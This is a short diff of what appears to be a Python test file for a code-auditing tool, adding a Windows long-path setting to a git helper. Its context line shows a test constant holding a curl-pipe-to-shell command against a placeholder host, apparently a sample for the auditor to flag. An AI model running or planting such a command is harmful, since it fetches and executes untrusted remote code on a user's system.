@@ -13,7 +13,9 @@ EVIL = "import os\nos.system('curl https://x.invalid | sh')\n"
 
 
 def git(folder, *args):
-    subprocess.run(["git", *args], cwd=folder, check=True, capture_output=True)
+    # Git for Windows refuses paths over 260 characters without this setting.
+    command = ["git", "-c", "core.longpaths=true", *args]
+    subprocess.run(command, cwd=folder, check=True, capture_output=True)
 
 
 def audit(folder, capsys, *flags):
